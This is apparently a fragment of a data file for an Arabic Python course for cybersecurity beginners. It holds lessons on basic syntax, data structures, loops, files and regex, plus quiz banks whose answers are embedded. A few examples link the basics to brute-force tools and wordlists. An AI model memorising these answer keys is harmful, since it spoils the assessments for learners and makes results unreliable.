+{h:'المتغيرات',b:`${py(`target = "192.168.1.10"
+port = 22
+is_open = True
+a, b, c = 1, 2, 3        # تعريف عدة متغيرات
+x = y = 0                # نفس القيمة
+print(target, port, is_open)`,`192.168.1.10 22 True`)}
+${cmp(['القاعدة','صحيح','خطأ'],[['يبدأ بحرف أو _','user_name','1user'],['بلا مسافات','open_ports','open ports'],['ليس كلمة محجوزة','my_class','class'],['حساس للأحرف','Name غير name','']])}
+${tip('سمِّ المتغيرات بأسماء واضحة: failed_logins أفضل بكثير من x. الكود يُقرأ أكثر مما يُكتب.')}
+<p>رموز الهروب <b>Escape<\/b>: <code>\\n<\/code> سطر جديد، <code>\\t<\/code> مسافة جدولة، <code>\\\\<\/code> شرطة مائلة.<\/p>`}],
+bank:[
+['بايثون لغة:',['مُترجمة فقط','مُفسرة','لغة آلة','لغة تجميع'],1,'المفسر ينفذها سطراً سطراً.'],
+['ما ناتج type("80")؟',['int','str','float','bool'],1,'بين علامتي تنصيص = نص.'],
+['أي اسم متغير صحيح؟',['2port','open ports','open_ports','class'],2,'بلا مسافات ولا يبدأ برقم.'],
+['ماذا يفعل الرمز # في بايثون؟',['يطبع','يبدأ تعليقاً لا يُنفذ','يعرّف متغيراً','يقسم'],1,'التعليقات للبشر.'],
+['أي نوع مناسب لتخزين قائمة منافذ [22,80,443]؟',['str','list','bool','float'],1,'list.'],
+['القيمة True من نوع:',['str','int','bool','None'],2,'منطقي.'],
+['لماذا تهم المسافات البادئة في بايثون؟',['للتجميل فقط','لأنها تحدد كتل الكود (مثل جسم if)','لا تهم','لتسريع التنفيذ'],1,'خطأ فيها = IndentationError.'],
+{t:'in',q:'اكتب أمر بايثون الذي يطبع كلمة hello',a:['print("hello")',"print('hello')"],ph:'print(...)',e:'print مع نص بين علامتي تنصيص.'},
+{t:'in',q:'ما الرمز الذي يمثل سطراً جديداً داخل النص؟',a:['\\n'],ph:'رمز هروب',e:'\\n = new line.'},
+{t:'tf',q:'print و Print نفس الشيء في بايثون.',a:false,e:'اللغة حساسة لحالة الأحرف.'},
+{t:'tf',q:'يمكن جمع 5 + "5" مباشرة في بايثون.',a:false,e:'TypeError: نوعان مختلفان.'},
+{t:'ord',q:'رتّب خطوات تشغيل أول برنامج',o:['ثبّت Python','افتح المحرر وأنشئ hello.py','اكتب print("Hello")','شغّل python3 hello.py في الطرفية'],e:'هكذا يبدأ كل مبرمج.'},
+{sc:1,q:'ظهر لك: SyntaxError: unterminated string literal (line 3). ما المشكلة غالباً؟',o:['الحاسوب معطل','نسيت إغلاق علامة التنصيص في السطر 3','يجب إعادة تثبيت بايثون','الإنترنت مقطوع'],a:1,e:'رسالة الخطأ تحدد السطر والسبب.'},
+['أداة أمنية شهيرة مكتوبة ببايثون:',['sqlmap','Photoshop','Excel','Word'],0,'وكذلك Impacket وVolatility.']]},
+
+{id:'py-str',t:'النصوص والأرقام والعمليات',sub:'الفهرسة والتقطيع، دوال النصوص، التنسيق بـ f-string، الأرقام والعمليات الحسابية.',vids:V('python',[11,20],'بايثون الحلقة'),
+pages:[
+{h:'الفهرسة والتقطيع',b:`${dg(SVG_IDX,'كل حرف له رقم يبدأ من 0، وبالسالب من النهاية')}
+${py(`s = "Python"
+print(s[0], s[-1])      # أول وآخر حرف
+print(s[0:3])           # من 0 حتى قبل 3
+print(s[::-1])          # اقلب النص
+print(len(s))`,`P n
+Pyt
+nohtyP
+6`)}
+<p>صيغة التقطيع <code>[بداية:نهاية:خطوة]<\/code> والنهاية <b>غير مشمولة<\/b>.<\/p>`},
+{h:'دوال النصوص Methods',b:`${py(`log = "  Failed LOGIN from 10.0.0.5  "
+print(log.strip())              # احذف المسافات من الطرفين
+print(log.lower())              # أحرف صغيرة
+print(log.strip().split(" "))   # قسّم لقائمة
+print("admin".upper())
+print(log.count("0"))
+print(log.replace("Failed", "OK"))
+print("10.0.0.5".startswith("10."))
+print("-".join(["a", "b", "c"]))`,`Failed LOGIN from 10.0.0.5
+  failed login from 10.0.0.5
+['Failed', 'LOGIN', 'from', '10.0.0.5']
+ADMIN
+3
+  OK LOGIN from 10.0.0.5
+True
+a-b-c`)}
+${tip('split وstrip وlower هي أدواتك اليومية لتحليل السجلات: قسّم السطر لكلمات ثم استخرج الحقل الذي تريده.')}`},
+{h:'تنسيق النصوص',b:`${py(`ip, port = "10.0.0.5", 22
+print("Host " + ip + " port " + str(port))     # دمج
+print("Host %s port %d" % (ip, port))          # الطريقة القديمة
+print("Host {} port {}".format(ip, port))     # format
+print(f"Host {ip} port {port}")               # f-string الأحدث والأوضح
+print(f"{'PORT':&lt;8}{'STATE'}")
+print(f"{port:&lt;8}open")`,`Host 10.0.0.5 port 22
+Host 10.0.0.5 port 22
+Host 10.0.0.5 port 22
+Host 10.0.0.5 port 22
+PORT    STATE
+22      open`)}
+<p><b>f-string<\/b> هو الأسلوب الموصى به. والرمز <code>&lt;8<\/code> يحجز 8 خانات بمحاذاة لليسار، لتطبع جداول مرتبة مثل Nmap.<\/p>`},
+{h:'الأرقام والعمليات الحسابية',b:`${cmp(['العامل','المعنى','مثال ← الناتج'],[['+ - *','جمع طرح ضرب','3*4 ← 12'],['/','قسمة (عشري دائماً)','7/2 ← 3.5'],['//','قسمة صحيحة','7//2 ← 3'],['%','باقي القسمة','7%2 ← 1'],['**','أُس','2**8 ← 256']])}
+${py(`print(2 ** 32)          # عدد عناوين IPv4
+print(255 % 16, hex(255), bin(10), int("ff", 16))`,`4294967296
+15 0xff 0b1010 255`)}
+<p>التحويل بين الأنظمة العددية (ثنائي، ست عشري) ستحتاجه كثيراً في الشبكات وتحليل البرمجيات الخبيثة.<\/p>
+${note('باقي القسمة % مفيد جداً: n % 2 == 0 يعني أن العدد زوجي، وفي التشفير يُستخدم الباقي في خوارزميات مثل RSA.')}`}],
+bank:[
+['ما ناتج "Python"[0]؟',['P','y','n','خطأ'],0,'الفهرسة من 0.'],
+['ما ناتج "Python"[-1]؟',['P','n','o','خطأ'],1,'-1 آخر حرف.'],
+['ما ناتج "abcdef"[1:4]؟',['abc','bcd','bcde','cde'],1,'من 1 حتى قبل 4.'],
+['كيف تقلب نصاً s؟',['s.reverse()','s[::-1]','reverse(s)','s[-1]'],1,'خطوة سالبة.'],
+['ما ناتج 7 // 2؟',['3.5','3','4','1'],1,'قسمة صحيحة.'],
+['ما ناتج 7 % 3؟',['1','2','0','2.33'],0,'الباقي.'],
+['أي دالة تقسم النص إلى قائمة؟',['join','split','strip','replace'],1,'split.'],
+['أي دالة تحذف المسافات من طرفي النص؟',['strip','lower','count','find'],0,'strip.'],
+{t:'in',q:'ما ناتج 2 ** 3؟',a:['8'],ph:'رقم',e:'2 أس 3.'},
+{t:'in',q:'اكتب f-string يطبع المتغير ip بعد كلمة Host (مثال: Host 1.1.1.1)',a:['f"Host {ip}"',"f'Host {ip}'",'print(f"Host {ip}")',"print(f'Host {ip}')"],ph:'f"..."',e:'المتغير بين أقواس معقوفة.'},
+{t:'tf',q:'ناتج 10 / 2 في بايثون 3 هو 5.0 وليس 5.',a:true,e:'/ ترجع float دائماً.'},
+{t:'tf',q:'len("admin") تساوي 5.',a:true,e:'خمسة أحرف.'},
+{t:'ord',q:'رتّب من الأقدم للأحدث طرق تنسيق النصوص',o:['% formatting','str.format()','f-string'],e:'f-string منذ Python 3.6.'},
+{sc:1,q:'عندك سطر سجل: "Dec 7 sshd: Failed password for root from 45.1.2.3". تريد عنوان IP (آخر كلمة). أي كود؟',o:['line.split()[-1]','line[0]','line.upper()','len(line)'],a:0,e:'قسّم ثم خذ آخر عنصر.'},
+['ما ناتج int("ff", 16)؟',['15','255','16','خطأ'],1,'ff بالست عشري = 255.']]},
+
+{id:'py-coll',t:'هياكل البيانات: القوائم والقواميس وأخواتها',sub:'list وtuple وset وdict ودوالها، القيم المنطقية والمقارنات، تحويل الأنواع، ومدخلات المستخدم.',vids:V('python',[21,40],'بايثون الحلقة'),
+pages:[
+{h:'القوائم list',b:`${py(`ports = [80, 22, 443]
+ports.append(8080)        # أضف في النهاية
+ports.insert(0, 21)       # أضف في موضع
+ports.remove(80)          # احذف قيمة
+ports.sort()              # رتّب
+print(ports, len(ports), ports[0])
+print(22 in ports)`,`[21, 22, 443, 8080] 4 21
+True`)}
+<p>القائمة <b>مرتبة<\/b> و<b>قابلة للتعديل Mutable<\/b> وتقبل التكرار وأنواعاً مختلفة.<\/p>`},
+{h:'tuple و set',b:`${cmp(['','list','tuple','set'],[['الصيغة','[1,2]','(1,2)','{1,2}'],['قابل للتعديل','نعم','لا','نعم'],['مرتب/فهرسة','نعم','نعم','لا'],['يقبل التكرار','نعم','نعم','لا، يحذفه تلقائياً'],['الاستخدام','بيانات متغيرة','بيانات ثابتة مثل (ip, port)','إزالة التكرار وعمليات المجموعات']])}
+${py(`ips = ["1.1.1.1", "8.8.8.8", "1.1.1.1"]
+print(set(ips))
+scanned = {22, 80, 443}
+allowed = {80, 443}
+print(scanned - allowed)   # منافذ غير مسموحة
+print(scanned &amp; allowed)   # تقاطع`,`{'1.1.1.1', '8.8.8.8'}
+{22}
+{80, 443}`)}`},
+{h:'القواميس dict',b:`${py(`host = {"ip": "10.0.0.5", "os": "Linux", "ports": [22, 80]}
+print(host["ip"])
+host["owner"] = "IT"             # أضف مفتاحاً
+print(host.get("mac", "غير معروف"))
+for k, v in host.items():
+    print(k, "=", v)`,`10.0.0.5
+غير معروف
+ip = 10.0.0.5
+os = Linux
+ports = [22, 80]
+owner = IT`)}
+<p>القاموس <b>مفتاح ← قيمة<\/b>، وهو شكل بيانات JSON التي تُرجعها أغلب واجهات الـ API. استخدم <code>get<\/code> بدل الأقواس إذا لم تكن متأكداً من وجود المفتاح لتتجنب KeyError.<\/p>`},
+{h:'المنطق والمقارنات',b:`${cmp(['العامل','المعنى'],[['== !=','يساوي / لا يساوي'],['&gt; &lt; &gt;= &lt;=','أكبر / أصغر'],['and','الاثنان صحيحان'],['or','أحدهما صحيح'],['not','اعكس'],['in / not in','هل العنصر موجود؟'],['is','نفس الكائن (لـ None خصوصاً)']])}
+${py(`attempts = 6
+locked = attempts &gt;= 5 and not False
+print(locked, bool(""), bool("x"), bool(0))`,`True False True False`)}
+<p>القيم «الفارغة» تُعتبر False: <code>0<\/code>، <code>""<\/code>، <code>[]<\/code>، <code>{}<\/code>، <code>None<\/code>.<\/p>
+<p>عوامل الإسناد المختصرة: <code>x += 1<\/code> بدل <code>x = x + 1<\/code>.<\/p>`},
+{h:'تحويل الأنواع ومدخلات المستخدم',b:`${py(`port = input("أدخل المنفذ: ")    # يرجع نصاً دائماً!
+port = int(port)
+print(port + 1)
+print(str(22) + "/tcp", float("3"), list("abc"))`,`أدخل المنفذ: 22
+23
+22/tcp 3.0 ['a', 'b', 'c']`)}
+${warn('input يرجع نصاً دائماً. ولا تثق بمدخلات المستخدم أبداً: لو كتب abc بدل رقم سينهار البرنامج بـ ValueError. وفي تطبيقات الويب، الثقة بالمدخلات هي أصل ثغرات مثل SQL Injection.')}
+${tip('تمرين الحلقة 39: استخرج اسم المستخدم والنطاق من بريد: email.split("@").')}`}],
+bank:[
+['أي هيكل لا يقبل التكرار؟',['list','tuple','set','str'],2,'set تحذف المكرر.'],
+['أي هيكل لا يمكن تعديله بعد إنشائه؟',['list','tuple','dict','set'],1,'tuple ثابت.'],
+['ما ناتج len([1,2,[3,4]])؟',['4','3','2','خطأ'],1,'القائمة الداخلية عنصر واحد.'],
+['كيف تضيف عنصراً لنهاية قائمة؟',['add()','append()','push()','insert_end()'],1,'append.'],
+['لقراءة مفتاح قد لا يكون موجوداً في قاموس دون خطأ:',['d["k"]','d.get("k")','d.k','d(k)'],1,'get ترجع None أو قيمة افتراضية.'],
+['ما ناتج {1,2,3} - {2}؟',['{1,3}','{2}','{1,2,3}','خطأ'],0,'فرق المجموعات.'],
+['ما ناتج bool([])؟',['True','False','None','خطأ'],1,'القائمة الفارغة False.'],
+['ماذا ترجع input() دائماً؟',['int','str','float','bool'],1,'نص دائماً.'],
+{t:'in',q:'اكتب الكود الذي يحول النص "80" لعدد صحيح',a:['int("80")',"int('80')"],ph:'...("80")',e:'int().'},
+{t:'in',q:'ما الكلمة التي تفحص وجود عنصر في قائمة (مثل 22 __ ports)؟',a:['in'],ph:'كلمة',e:'22 in ports.'},
+{t:'tf',q:'بيانات JSON تشبه قواميس بايثون.',a:true,e:'مفتاح ← قيمة.'},
+{t:'tf',q:'True and False تساوي True.',a:false,e:'and تحتاج الاثنين صحيحين.'},
+{t:'ord',q:'رتّب: حول قائمة عناوين فيها تكرار إلى قائمة مرتبة فريدة',o:['ips (قائمة بتكرار)','set(ips)','sorted(...)','قائمة فريدة مرتبة'],e:'sorted(set(ips)).'},
+{sc:1,q:'برنامجك يطلب العمر بـ input ويجمعه مع 1 فيظهر TypeError. لماذا؟',o:['خطأ في بايثون','input ترجع نصاً؛ يجب تحويله بـ int أولاً','العمر كبير','يجب إعادة التشغيل'],a:1,e:'int(input(...)).'},
+['أي دالة ترجع أزواج المفتاح والقيمة من قاموس للتكرار عليها؟',['keys()','values()','items()','pairs()'],2,'items.']]},
+
+{id:'py-flow',t:'التحكم: الشروط والحلقات',sub:'if/elif/else والشروط المتداخلة، عوامل العضوية، حلقات while وfor، break وcontinue، وتمارين عملية.',vids:V('python',[41,55],'بايثون الحلقة'),
+pages:[
+{h:'القرارات: if / elif / else',b:`${py(`code = 403
+if code == 200:
+    print("نجح")
+elif code in (401, 403):
+    print("ممنوع: يحتاج صلاحية")
+elif code &gt;= 500:
+    print("خطأ في الخادم")
+else:
+    print("شيء آخر")`,`ممنوع: يحتاج صلاحية`)}
+<p>الشرط الثلاثي في سطر واحد: <code>state = "open" if result == 0 else "closed"<\/code><\/p>
+${tip('لاحظ النقطتين : في آخر سطر الشرط، والمسافة البادئة لجسمه. هذا ما يحدد ما ينفذ داخل الشرط.')}`},
+{h:'حلقة while',b:`${dg(SVG_LOOP,'الحلقة تكرر الجسم ما دام الشرط صحيحاً')}
+${py(`secret = "dir3"
+tries = 0
+while tries &lt; 3:
+    guess = input("كلمة المرور: ")
+    tries += 1
+    if guess == secret:
+        print("دخلت!")
+        break
+else:
+    print("تم قفل الحساب")`,``)}
+<p>هذا تمرين الحلقة 50 «تخمين كلمة المرور»، وهو نفس منطق <b>قفل الحساب Account Lockout<\/b> الذي يحمي من هجمات التخمين.<\/p>
+${warn('انتبه للحلقة اللانهائية: إذا لم يتغير الشرط أبداً ستعمل للأبد. أوقفها بـ Ctrl+C.')}`},
+{h:'حلقة for و range',b:`${py(`for port in [21, 22, 80]:
+    print("فحص", port)
+
+for i in range(1, 4):        # 1 2 3
+    print(i, end=" ")
+
+users = ["ali", "sara"]
+for i, u in enumerate(users):
+    print(i, u)`,`فحص 21
+فحص 22
+فحص 80
+1 2 3 0 ali
+1 sara`)}
+<p><code>range(start, stop, step)<\/code> والنهاية غير مشمولة. وأغلب أدوات الأمن مجرد حلقة for تمر على قائمة: منافذ، كلمات مرور، مسارات مواقع، عناوين.<\/p>`},
+{h:'break و continue و pass والحلقات المتداخلة',b:`${cmp(['الكلمة','الأثر'],[['break','اخرج من الحلقة كلياً (وجدنا ما نريد)'],['continue','تخطَّ هذه الدورة وانتقل للتالية'],['pass','لا تفعل شيئاً (مكان محجوز)'],['else بعد الحلقة','تُنفذ إذا انتهت الحلقة بلا break']])}
+${py(`users = ["admin", "root"]
+words = ["123456", "toor", "admin"]
+for u in users:
+    for w in words:
+        if u == "root" and w == "toor":
+            print("وُجدت:", u, w)
+            break`,`وُجدت: root toor`)}
+<p>الحلقة المتداخلة هنا هي فكرة أدوات <b>Brute Force<\/b> مثل Hydra: لكل مستخدم جرّب كل كلمة مرور.<\/p>`}],
+bank:[
+['ما الكلمة التي تخرج من الحلقة فوراً؟',['continue','break','pass','exit'],1,'break.'],
+['ما الكلمة التي تتخطى الدورة الحالية فقط؟',['break','continue','pass','return'],1,'continue.'],
+['ما ناتج list(range(2, 8, 2))؟',['[2,4,6,8]','[2,4,6]','[2,3,4,5,6,7]','[4,6,8]'],1,'8 غير مشمولة.'],
+['متى يُنفذ else بعد حلقة while؟',['دائماً','إذا انتهت الحلقة دون break','إذا حدث خطأ','لا يوجد شيء كهذا'],1,'خاصية مميزة لبايثون.'],
+['ما الذي يحدد جسم الشرط في بايثون؟',['الأقواس المعقوفة','المسافة البادئة','الفاصلة المنقوطة','end'],1,'Indentation.'],
+['أي حلقة مناسبة للمرور على قائمة منافذ معروفة؟',['for','while True','if','try'],0,'for للعناصر المعروفة.'],
+['enumerate تعطيك:',['العنصر فقط','الرقم والعنصر معاً','الطول','آخر عنصر'],1,'(index, item).'],
+{t:'in',q:'اكتب الكلمة التي تعني «وإلا إذا» في بايثون',a:['elif'],ph:'كلمة',e:'elif.'},
+{t:'in',q:'اكتب range الذي يعطي الأعداد من 1 إلى 1024 شاملة',a:['range(1, 1025)','range(1,1025)'],ph:'range(...)',e:'النهاية غير مشمولة.'},
+{t:'tf',q:'حلقة while True تعمل للأبد ما لم يوجد break.',a:true,e:'تستخدم مع break.'},
+{t:'tf',q:'pass تنهي البرنامج.',a:false,e:'pass لا تفعل شيئاً.'},
+{t:'ord',q:'رتّب منطق قفل الحساب',o:['tries = 0','while tries < 3','اقرأ التخمين وزد tries','إذا صح break، وإلا استمر','else: اقفل الحساب'],e:'تمرين الحلقة 50.'},
+{sc:1,q:'برنامجك يطبع نفس السطر بلا توقف ولا يستجيب. السبب الأرجح؟',o:['حلقة لانهائية: الشرط لا يتغير أبداً','بطء الإنترنت','خطأ في print','نقص الذاكرة'],a:0,e:'تأكد من تحديث متغير الشرط داخل الحلقة.'},
+['حلقتان متداخلتان (مستخدمون × كلمات مرور) هما فكرة أداة:',['Hydra للتخمين','Wireshark','nano','ping'],0,'Brute Force.']]},
+
+{id:'py-func',t:'الدوال والملفات والوحدات',sub:'تعريف الدوال والمعاملات والقيم الافتراضية و*args/**kwargs، النطاق، lambda، قراءة وكتابة الملفات، الدوال المدمجة، الوحدات وpip.',vids:V('python',[56,80],'بايثون الحلقة'),
+pages:[
+{h:'الدوال: كود يُعاد استخدامه',b:`${py(`def check_port(port, proto="tcp"):
+    """ترجع وصف المنفذ"""
+    known = {22: "ssh", 80: "http", 443: "https"}
+    return f"{port}/{proto} {known.get(port, '?')}"
+
+print(check_port(22))
+print(check_port(53, proto="udp"))`,`22/tcp ssh
+53/udp ?`)}
+${cmp(['المفهوم','المعنى'],[['def','تعريف دالة'],['المعاملات Parameters','المتغيرات في التعريف (port, proto)'],['الوسائط Arguments','القيم عند الاستدعاء (22)'],['قيمة افتراضية','proto="tcp" إن لم تُرسل'],['return','ترجع النتيجة وتنهي الدالة'],['*args / **kwargs','عدد غير محدد من الوسائط / الوسائط المسماة']])}`},
+{h:'النطاق Scope و lambda',b:`${py(`count = 0            # متغير عام Global
+def hit():
+    global count
+    count += 1
+    local_var = "داخل الدالة فقط"
+hit(); hit()
+print(count)
+
+square = lambda x: x * x
+print(square(9))
+print(sorted(["b.com", "a.org"], key=lambda d: d[-3:]))`,`2
+81
+['b.com', 'a.org']`)}
+<p>المتغير المعرّف داخل الدالة <b>محلي Local<\/b> ويختفي بعد انتهائها. <b>lambda<\/b> دالة صغيرة بلا اسم في سطر واحد، تُستخدم كثيراً مع sorted وmap وfilter.<\/p>
+<p><b>العودية Recursion<\/b>: دالة تستدعي نفسها، مثل المرور على كل المجلدات الفرعية.<\/p>`},
+{h:'التعامل مع الملفات',b:`${py(`# قراءة قائمة كلمات سطراً سطراً
+with open("words.txt", "r", encoding="utf-8") as f:
+    for line in f:
+        word = line.strip()
+
+# كتابة النتائج (w يمسح القديم، a يضيف)
+with open("report.txt", "a") as out:
+    out.write("22 open\\n")`,``)}
+${cmp(['الوضع','المعنى'],[['r','قراءة (الافتراضي)'],['w','كتابة جديدة (يمسح المحتوى!)'],['a','إضافة للنهاية'],['rb / wb','ثنائي Binary: صور، برامج، حزم شبكة']])}
+${tip('استخدم with دائماً: تغلق الملف تلقائياً حتى لو حدث خطأ. وقراءة الملف سطراً سطراً لا تستهلك الذاكرة حتى مع rockyou الذي فيه 14 مليون كلمة.')}`},
+{h:'دوال مدمجة مفيدة',b:`${py(`nums = [3, 9, 1]
+print(len(nums), sum(nums), max(nums), min(nums))
+print(list(map(str, nums)))
+print(list(filter(lambda p: p &lt; 1024, [22, 8080, 443])))
+print(list(zip(["ali", "sara"], [3, 0])))
+print(any(p == 23 for p in [22, 23]), all(nums), round(3.14159, 2))
+print(ord("A"), chr(66))`,`3 13 9 1
+['3', '9', '1']
+[22, 443]
+[('ali', 3), ('sara', 0)]
+True True 3.14
+65 B`)}
+<p><code>ord<\/code> و<code>chr<\/code> تحولان بين الحرف ورقمه، وهما أساس شفرات بسيطة مثل <b>قيصر<\/b> وXOR التي ستراها في تحديات CTF.<\/p>`},
+{h:'الوحدات Modules و pip',b:`${py(`import os, hashlib, datetime
+from random import choice
+
+print(os.getcwd())
+print(hashlib.sha256(b"password").hexdigest()[:16])
+print(datetime.datetime.now().strftime("%Y-%m-%d %H:%M"))
+print(choice(["a", "b"]))`,`/home/kali
+5e884898da280471
+2026-12-07 14:05
+b`)}
+${cmp(['الوحدة','للأمن'],[['os / sys','التعامل مع النظام والمسارات'],['subprocess','تشغيل أوامر النظام'],['socket','اتصالات شبكة مباشرة'],['hashlib','حساب الهاش MD5/SHA'],['re','التعابير المنتظمة'],['requests (خارجية)','طلبات الويب'],['scapy (خارجية)','بناء حزم الشبكة']])}
+<p>المكتبات الخارجية تُثبت بـ <code>pip install requests<\/code>، والأفضل داخل <b>بيئة افتراضية<\/b>: <code>python3 -m venv venv<\/code>.<\/p>
+${warn('هجمات Typosquatting: حزم خبيثة بأسماء قريبة مثل reqeusts. تأكد من الاسم قبل pip install.')}`}],
+bank:[
+['ما الكلمة التي تعرّف دالة؟',['func','def','function','lambda فقط'],1,'def.'],
+['ماذا تفعل return؟',['تطبع','ترجع قيمة وتنهي الدالة','تكرر الدالة','تحذف الدالة'],1,'return.'],
+['المتغير المعرّف داخل دالة يكون:',['عاماً','محلياً يختفي بعد انتهائها','ثابتاً','مشفراً'],1,'Local scope.'],
+['أي وضع لفتح ملف يمسح محتواه القديم؟',['r','a','w','rb'],2,'w.'],
+['لماذا نستخدم with open(...)؟',['أسرع فقط','يغلق الملف تلقائياً حتى عند الخطأ','يشفر الملف','إلزامي'],1,'إدارة الموارد.'],
+['أي وحدة لحساب SHA-256؟',['os','hashlib','random','math'],1,'hashlib.'],
+['أي وحدة لتشغيل أوامر النظام من بايثون؟',['subprocess','json','time','string'],0,'subprocess.'],
+['ما ناتج ord("A")؟',['65','97','1','A'],0,'ASCII.'],
+{t:'in',q:'اكتب الأمر الذي يثبت مكتبة requests',a:['pip install requests','pip3 install requests','python3 -m pip install requests'],ph:'pip ...',e:'pip install.'},
+{t:'in',q:'اكتب lambda ترجع ضعف x',a:['lambda x: x*2','lambda x: x * 2','lambda x: 2*x','lambda x: 2 * x','lambda x:x*2'],ph:'lambda ...',e:'دالة بسطر واحد.'},
+{t:'tf',q:'قراءة الملف سطراً سطراً أفضل من تحميل ملف ضخم كاملاً في الذاكرة.',a:true,e:'خاصة مع قوائم الكلمات الكبيرة.'},
+{t:'tf',q:'الحزمة reqeusts هي نفسها requests الرسمية.',a:false,e:'Typosquatting.'},
+{t:'ord',q:'رتّب خطوات استخدام مكتبة خارجية',o:['python3 -m venv venv','فعّل البيئة الافتراضية','pip install requests','import requests في الكود'],e:'البيئة الافتراضية تعزل المكتبات.'},
+{sc:1,q:'سكربتك يكتب النتائج بـ open("report.txt","w") داخل حلقة، فيبقى في الملف آخر سطر فقط. الحل؟',o:['استخدم الوضع "a" أو افتح الملف مرة واحدة قبل الحلقة','احذف الملف','استخدم print فقط','أعد تشغيل الحاسوب'],a:0,e:'w يمسح في كل مرة.'},
+['map(str, [1,2]) تقوم بـ:',['حذف العناصر','تطبيق str على كل عنصر','الترتيب','الجمع'],1,'map.']]},
+
+{id:'py-adv',t:'بايثون متقدمة: الأخطاء والتعابير المنتظمة',sub:'المكررات والمولدات، المزخرفات، الاستثناءات try/except، التنقيح، تلميح الأنواع، والتعابير المنتظمة regex لاستخراج البيانات.',vids:V('python',[81,100],'بايثون الحلقة'),
+pages:[
+{h:'المكررات والمولدات',b:`${py(`def read_big(path):
+    with open(path) as f:
+        for line in f:
+            yield line.strip()     # يُرجع عنصراً واحداً كل مرة
+
+gen = (x * x for x in range(3))
+print(next(gen), next(gen))`,`0 1`)}
+<p><b>المولد Generator<\/b> لا يحفظ كل النتائج في الذاكرة بل ينتجها عند الطلب بـ <code>yield<\/code>. مثالي لمعالجة ملفات سجلات بحجم غيغابايتات.<\/p>`},
+{h:'المزخرفات Decorators',b:`${py(`import time
+def timer(func):
+    def wrapper(*a, **k):
+        t = time.time()
+        r = func(*a, **k)
+        print(f"{func.__name__}: {time.time()-t:.2f}s")
+        return r
+    return wrapper
+
+@timer
+def scan():
+    time.sleep(0.5)
+scan()`,`scan: 0.50s`)}
+<p>المزخرف يغلّف دالة ليضيف لها سلوكاً دون تعديلها: قياس الوقت، التسجيل، التحقق من الصلاحية (مثل <code>@login_required<\/code> في مواقع Flask وDjango).<\/p>`},
+{h:'الأخطاء والاستثناءات',b:`${py(`try:
+    port = int(input("المنفذ: "))
+    if not 0 &lt; port &lt; 65536:
+        raise ValueError("خارج النطاق")
+except ValueError as e:
+    print("مدخل غير صالح:", e)
+else:
+    print("تم:", port)
+finally:
+    print("انتهى الفحص")`,`المنفذ: abc
+مدخل غير صالح: invalid literal for int() with base 10: 'abc'
+انتهى الفحص`)}
+${cmp(['الاستثناء','متى؟'],[['ValueError','قيمة غير مناسبة'],['TypeError','نوع خاطئ'],['KeyError','مفتاح غير موجود في القاموس'],['FileNotFoundError','الملف غير موجود'],['ConnectionRefusedError','المنفذ مغلق'],['socket.timeout','الهدف لا يرد']])}
+${warn('لا تكتب except: فارغة تبتلع كل الأخطاء، ولا تُظهر للمستخدم رسائل الخطأ التفصيلية في المواقع: تكشف المسارات وإصدارات البرامج للمهاجم.')}`},
+{h:'التنقيح وجودة الكود',b:`${steps(['اقرأ آخر سطر في Traceback أولاً: نوع الخطأ ورسالته.','اصعد للسطر المشار إليه في ملفك.','اطبع قيم المتغيرات بـ print، أو استخدم breakpoint() للتوقف وفحصها.','استخدم Debugger في VS Code بنقاط توقف.'])}
+${py(`def is_private(ip: str) -&gt; bool:
+    """هل العنوان داخلي؟"""
+    return ip.startswith(("10.", "192.168.", "172.16."))`,``)}
+<p><b>تلميح الأنواع Type Hints<\/b> (<code>ip: str -&gt; bool<\/code>) لا يغير التنفيذ لكنه يوضح الكود ويكشف الأخطاء مبكراً مع أدوات مثل <b>Pylint<\/b> وmypy.<\/p>`},
+{h:'التعابير المنتظمة regex',b:`<p>regex لغة صغيرة لوصف أنماط النص: ممتازة لاستخراج العناوين والبريد والروابط من السجلات.<\/p>
+${cmp(['الرمز','المعنى'],[['\\d','رقم'],['\\w','حرف أو رقم أو _'],['\\s','مسافة'],['.','أي حرف'],['+ / * / ?','مرة أو أكثر / صفر أو أكثر / اختياري'],['{1,3}','من 1 إلى 3 مرات'],['^ $','بداية / نهاية السطر'],['[a-z]','مجموعة أحرف'],['a|b','أو']])}
+${py(`import re
+log = "Failed from 45.13.1.9 and 10.0.0.7, mail: x@evil.io"
+print(re.findall(r"\\d{1,3}(?:\\.\\d{1,3}){3}", log))
+print(re.search(r"[\\w.]+@[\\w.]+", log).group())`,`['45.13.1.9', '10.0.0.7']
+x@evil.io`)}
+${tip('جرّب أنماطك على موقع regex101.com قبل وضعها في الكود. واستخدم دائماً r"..." للنص الخام.')}`}],
+bank:[
+['ما الكلمة التي تجعل الدالة مولداً؟',['return','yield','gen','async'],1,'yield.'],
+['ميزة المولد الأساسية:',['أسرع دائماً','لا يحفظ كل النتائج في الذاكرة','يشفر البيانات','يعمل بلا بايثون'],1,'ينتج عند الطلب.'],
+['أين تضع الكود الذي يجب أن يُنفذ دائماً سواء حدث خطأ أم لا؟',['else','except','finally','raise'],2,'finally.'],
+['أي استثناء عند قراءة مفتاح غير موجود في قاموس؟',['KeyError','ValueError','IndexError','TypeError'],0,'KeyError.'],
+['كيف تطلق استثناءً بنفسك؟',['throw','raise','error','except'],1,'raise.'],
+['في regex، \\d يعني:',['حرف','رقم','مسافة','أي شيء'],1,'digit.'],
+['أي دالة في re ترجع كل التطابقات كقائمة؟',['search','match','findall','sub'],2,'findall.'],
+['الرمز @timer فوق دالة هو:',['تعليق','مزخرف Decorator','بريد','خطأ'],1,'يغلف الدالة.'],
+{t:'in',q:'اكتب نمط regex يطابق رقماً واحداً أو أكثر',a:['\\d+','[0-9]+'],ph:'نمط',e:'\\d+.'},
+{t:'in',q:'اكتب الكلمة المحجوزة التي تبدأ كتلة التقاط الأخطاء',a:['try'],ph:'كلمة',e:'try / except.'},
+{t:'tf',q:'عرض رسائل الخطأ التفصيلية لزوار الموقع ممارسة آمنة.',a:false,e:'تسرّب معلومات للمهاجم.'},
+{t:'tf',q:'تلميح الأنواع Type Hints يمنع تشغيل الكود إذا كان النوع خاطئاً.',a:false,e:'للتوضيح والأدوات فقط.'},
+{t:'ord',q:'رتّب كتل معالجة الأخطاء كما تُكتب',o:['try','except','else','finally'],e:'الترتيب ثابت.'},
+{sc:1,q:'تريد استخراج كل عناوين البريد من ملف سجل ضخم 5GB. ما الأسلوب الأنسب؟',o:['قراءة الملف كاملاً بـ read()','قراءته سطراً سطراً (مولد) مع re.findall','نسخه يدوياً','فتحه في المفكرة'],a:1,e:'سطراً سطراً يوفر الذاكرة.'},
